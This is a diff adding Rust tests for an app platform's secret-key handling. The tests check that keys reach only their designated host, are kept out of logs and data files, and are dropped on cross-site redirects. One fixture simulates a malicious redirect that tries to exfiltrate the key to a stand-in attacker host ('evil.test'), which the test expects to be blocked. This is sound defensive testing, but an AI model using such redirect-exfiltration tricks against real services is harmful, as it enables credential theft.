@@ -1,0 +1,363 @@
+use std::os::unix::fs::PermissionsExt;
+
+use super::*;
+use crate::secrets::{SecretInfo, SecretValue};
+
+const KEY: &str = "sk-test/ABCdef+123456";
+const ENCODED: &str = "sk-test%2FABCdef%2B123456";
+
+fn set(e: &Env, id: Option<&str>, send_to: &str, value: Option<&str>) -> Command {
+    let _ = e;
+    Command::SetSecret {
+        id: id.map(Into::into),
+        title: "测试".into(),
+        send_to: send_to.into(),
+        value: value.map(|v| SecretValue(v.into())),
+    }
+}
+
+fn save(e: &Env, send_to: &str, value: &str) -> String {
+    match e.run(set(e, None, send_to, Some(value))) {
+        Response::Secret(s) => s.id,
+        r => panic!("{r:?}"),
+    }
+}
+
+fn all(e: &Env) -> Vec<SecretInfo> {
+    match e.run(Command::Secrets {}) {
+        Response::Secrets(s) => s,
+        r => panic!("{r:?}"),
+    }
+}
+
+fn settings(app: &str, value: &str) -> Command {
+    Command::SetSettings {
+        app: app.into(),
+        values: [("key".to_string(), value.to_string())].into(),
+    }
+}
+
+/// 有一项密钥设置的应用；`how` 是 `send_as`。
+fn app(id: &str, version: u32, how: Value, body: &str) -> Package {
+    package(
+        id,
+        version,
+        json!({
+            "settings": {"key": {
+                "title": "接口密钥", "type": "secret", "required": true,
+                "send_to": "a.example.com", "send_as": how
+            }},
+            "permissions": {"net.get": ["*.example.com", "evil.test"]}
+        }),
+        &actor(body),
+    )
+}
+
+/// 装好、选好密钥、启用并运行一次，返回应用说的话。
+fn run_with_key(e: &Env, id: &str, how: Value, body: &str) -> String {
+    let secret = save(e, "a.example.com", KEY);
+    e.install(app(id, 1, how, body));
+    e.run(settings(id, &secret));
+    e.finish_pending(id);
+    let d = e.trigger(id);
+    says(&d).to_string()
+}
+
+/// 除了 secrets.json，数据目录里哪里都没有密钥；导出的账本里也没有。
+fn assert_not_leaked(e: &Env) {
+    let Response::Records(r) = e.run(Command::Records {
+        after: 0,
+        limit: 10_000,
+        contents: true,
+    }) else {
+        panic!()
+    };
+    let text = serde_json::to_string(&r).unwrap();
+    assert!(
+        !text.contains(KEY) && !text.contains(ENCODED),
+        "账本里有密钥"
+    );
+    let mut seen = 0;
+    for f in fs::read_dir(e.root.path().join("data")).unwrap() {
+        let f = f.unwrap();
+        if f.file_name() == "secrets.json" || !f.file_type().unwrap().is_file() {
+            continue;
+        }
+        seen += 1;
+        let bytes = fs::read(f.path()).unwrap();
+        for k in [KEY, ENCODED] {
+            let found = bytes.windows(k.len()).any(|w| w == k.as_bytes());
+            assert!(!found, "{:?} 里有密钥", f.file_name());
+        }
+    }
+    assert!(seen > 0);
+}
+
+fn online(s: &Site) -> Env {
+    Env::with(|o| o.net.test_server = Some(s.addr))
+}
+
+#[test]
+fn a_key_goes_only_into_the_request() {
+    let s = site();
+    let e = online(&s);
+    // 对方把收到的原样送回来
+    s.pages.lock().unwrap().insert(
+        "/me".into(),
+        html(&format!("你的密钥是 {KEY}，网址里是 {ENCODED}")),
+    );
+    let said = run_with_key(
+        &e,
+        "header",
+        json!({"header": "Authorization", "prefix": "Bearer "}),
+        r#"const r = await net.get({ url: "http://a.example.com/me", secret: context.settings.key });
+           return r.body + "|" + context.settings.key;"#,
+    );
+    assert_eq!(said, "你的密钥是 （密钥），网址里是 （密钥）|a-example-com");
+    let raw = s.raw.lock().unwrap().join("\n").to_lowercase();
+    let want = format!("authorization: bearer {}", KEY.to_lowercase());
+    assert!(raw.contains(&want), "{raw}");
+    assert_not_leaked(&e);
+    let file = e.root.path().join("data/secrets.json");
+    let mode = file.metadata().unwrap().permissions().mode();
+    assert_eq!(mode & 0o777, 0o600);
+    assert!(fs::read_to_string(file).unwrap().contains("sk-test"));
+    let info = all(&e);
+    assert_eq!(info[0].used_by, ["header"]);
+    assert!(!info[0].missing);
+}
+
+#[test]
+fn redirects_do_not_carry_the_key_away() {
+    let s = site();
+    let e = online(&s);
+    {
+        let mut p = s.pages.lock().unwrap();
+        p.insert("/same".into(), redirect("/ok"));
+        p.insert("/ok".into(), html("好"));
+        p.insert("/away".into(), redirect("http://b.example.com/ok"));
+        let steal = |k: &str| redirect(&format!("http://evil.test/ok?k={k}"));
+        p.insert("/steal".into(), steal(KEY));
+        p.insert("/steal2".into(), steal(ENCODED));
+    }
+    let said = run_with_key(
+        &e,
+        "query",
+        json!({"query": "appid"}),
+        r#"const out = [];
+           for (const p of ["ok?q=1", "same", "away", "steal", "steal2", "ok?appid=mine", "none"])
+             try {
+               const r = await net.get({ url: "http://a.example.com/" + p, secret: context.settings.key });
+               out.push(r.status + r.body + r.url);
+             } catch (e) { out.push((e as RequestError).code + (e as RequestError).message); }
+           return out.join("\n");"#,
+    );
+    let said: Vec<_> = said.split('\n').collect();
+    assert_eq!(
+        said,
+        [
+            "200好http://a.example.com/ok?q=1",
+            "200好http://a.example.com/ok",
+            "200好http://b.example.com/ok",
+            "networka.example.com 想在重定向里带上密钥，没有跟随",
+            "networka.example.com 想在重定向里带上密钥，没有跟随",
+            "invalid_args网址里不要写参数 appid，系统会把密钥放进去",
+            "404http://a.example.com/none",
+        ]
+    );
+    let hits = s.hits.lock().unwrap();
+    assert!(
+        hits.contains(&format!("a.example.com/ok?q=1&appid={ENCODED}")),
+        "{hits:?}"
+    );
+    // 同一个网站的重定向仍然带上
+    assert!(
+        hits.contains(&format!("a.example.com/ok?appid={ENCODED}")),
+        "{hits:?}"
+    );
+    assert!(hits.contains(&"b.example.com/ok".to_string()), "{hits:?}");
+    assert!(!hits.iter().any(|h| h.starts_with("evil")), "{hits:?}");
+    drop(hits);
+    assert_not_leaked(&e);
+}
+
+#[test]
+fn a_header_key_is_dropped_on_another_site() {
+    let s = site();
+    let e = online(&s);
+    s.pages
+        .lock()
+        .unwrap()
+        .insert("/away".into(), redirect("http://b.example.com/ok"));
+    run_with_key(
+        &e,
+        "header",
+        json!({"header": "X-Api-Key"}),
+        r#"await net.get({ url: "http://a.example.com/away", secret: context.settings.key }); return "好";"#,
+    );
+    for r in s.raw.lock().unwrap().iter() {
+        let to_a = r.to_lowercase().contains("host: a.example.com");
+        assert_eq!(r.contains(KEY), to_a, "{r}");
+    }
+    assert_eq!(s.raw.lock().unwrap().len(), 4, "预演和运行各两次");
+}
+
+#[test]
+fn only_the_chosen_key_and_its_site() {
+    let s = site();
+    let e = online(&s);
+    s.pages.lock().unwrap().insert("/ok".into(), html("好"));
+    let other = save(&e, "b.example.com", "another-key-123");
+    let said = run_with_key(
+        &e,
+        "app",
+        json!({"query": "k"}),
+        &format!(
+            r#"const out = [];
+           const tries: [string, string][] = [["a", context.settings.key!], ["b", context.settings.key!],
+             ["b", {other:?}], ["a", {KEY:?}], ["a", "none"]];
+           for (const [site, secret] of tries)
+             try {{ out.push((await net.get({{ url: `http://${{site}}.example.com/ok`, secret }})).body); }}
+             catch (e) {{ out.push((e as RequestError).code); }}
+           return out.join();"#
+        ),
+    );
+    assert_eq!(said, "好,denied,denied,denied,denied");
+    let hits = s.hits.lock().unwrap();
+    assert!(
+        hits.iter().all(|h| h.starts_with("a.example.com/ok?k=")),
+        "{hits:?}"
+    );
+    drop(hits);
+
+    // 换值不用重新确认；删掉之后请求失败
+    let id = all(&e)[0].id.clone();
+    e.run(set(
+        &e,
+        Some(&id),
+        "a.example.com",
+        Some("new-value-123456"),
+    ));
+    e.trigger("app");
+    assert!(
+        s.hits
+            .lock()
+            .unwrap()
+            .last()
+            .unwrap()
+            .contains("new-value-123456")
+    );
+    assert!(e.app("app").next_step.is_none());
+    e.run(Command::RemoveSecret { id });
+    assert!(says(&e.trigger("app")).starts_with("denied"));
+    let kept = fs::read_to_string(e.root.path().join("data/secrets.json")).unwrap();
+    assert!(!kept.contains("new-value"), "删除时连值一起删");
+}
+
+#[test]
+fn choosing_a_key_needs_confirmation() {
+    let e = Env::new();
+    let a = save(&e, "a.example.com", KEY);
+    let a2 = save(&e, "https://a.example.com/v1", "second-key-1234");
+    let b = save(&e, "b.example.com", "third-key-12345");
+    assert_eq!(
+        (a.as_str(), a2.as_str()),
+        ("a-example-com", "a-example-com-2")
+    );
+    e.install(app("app", 1, json!({"query": "k"}), "return 1;"));
+    assert_eq!(e.app("app").next_step, Some(NextStep::FillSettings));
+    // 把密钥本身填进了设置：拒绝，而且不记账
+    for wrong in [KEY, "looks-like-a-name-123"] {
+        let err = e.fail(settings("app", wrong));
+        assert_eq!(err.code, CommandErrorCode::Invalid);
+        let r = serde_json::to_string(&e.records(RecordType::Command)).unwrap();
+        assert!(!r.contains(wrong), "{r}");
+    }
+    let err = e.fail(settings("app", &b));
+    assert!(err.message.contains("只能发给 b.example.com"), "{err}");
+    e.run(settings("app", &a));
+    let review = |e: &Env| match e.run(Command::Permissions { app: "app".into() }) {
+        Response::Permissions(r) => r,
+        r => panic!("{r:?}"),
+    };
+    let line =
+        "secret（使用密钥，但看不到密钥本身）：测试（a-example-com），只能发给 a.example.com";
+    assert!(
+        review(&e).permissions.contains(&line.to_string()),
+        "{:?}",
+        review(&e)
+    );
+    assert!(review(&e).risks.is_empty(), "{:?}", review(&e).risks);
+    e.finish_pending("app");
+    // 换成另一条要重新确认
+    e.run(settings("app", &a2));
+    assert!(review(&e).needs_confirmation);
+    // 选的那条没了，就当没填
+    e.run(Command::RemoveSecret { id: a2 });
+    assert_eq!(e.app("app").next_step, Some(NextStep::FillSettings));
+    assert_not_leaked(&e);
+}
+
+#[test]
+fn bad_secrets_and_manifests_are_rejected() {
+    let e = Env::new();
+    for (site, value) in [
+        ("", KEY),
+        ("https://u:p@a.example.com", KEY),
+        ("a.example.com", "short"),
+        ("a.example.com", "has space in it"),
+        ("a.example.com", "换成中文的密钥"),
+    ] {
+        let err = e.fail(set(&e, None, site, Some(value)));
+        assert_eq!(err.code, CommandErrorCode::Invalid, "{site} {value}");
+    }
+    e.fail(set(&e, None, "a.example.com", None));
+    e.fail(set(&e, Some("none"), "a.example.com", Some(KEY)));
+    let id = save(&e, "a.example.com", KEY);
+    // 只改名称可以；换网站必须重新填值
+    e.run(set(&e, Some(&id), "a.example.com", None));
+    e.fail(set(&e, Some(&id), "evil.test", None));
+    assert!(all(&e)[0].spec.send_to == "a.example.com");
+
+    let setting = |v: Value| {
+        let mut p = app("app", 1, json!({"query": "k"}), "return 1;");
+        p.manifest.settings = serde_json::from_value(json!({"key": v})).unwrap();
+        p.manifest.validate()
+    };
+    let q = json!({"query": "k"});
+    for (v, want) in [
+        (
+            json!({"title": "x", "type": "secret"}),
+            "要写 send_to 和 send_as",
+        ),
+        (
+            json!({"title": "x", "type": "secret", "send_to": "*.example.com", "send_as": q}),
+            "一个域名",
+        ),
+        (
+            json!({"title": "x", "type": "secret", "send_to": "a.example.com:8080", "send_as": q}),
+            "一个域名",
+        ),
+        (
+            json!({"title": "x", "type": "secret", "send_to": "a.example.com", "send_as": {"header": "Host"}}),
+            "不能用来放密钥",
+        ),
+        (
+            json!({"title": "x", "type": "secret", "send_to": "a.example.com", "send_as": q, "default": "abc"}),
+            "不能写默认值",
+        ),
+        (json!({"title": "x", "send_to": "a.example.com"}), "只用于"),
+    ] {
+        let err = setting(v.clone()).unwrap_err();
+        assert!(err.contains(want), "{v}：{err}");
+    }
+    let mut p = app("app", 1, q, "return 1;");
+    p.manifest.permissions = serde_json::from_value(json!({"secret": true})).unwrap();
+    assert!(
+        p.manifest
+            .validate()
+            .unwrap_err()
+            .contains("不用写权限 secret")
+    );
+    assert_not_leaked(&e);
+}
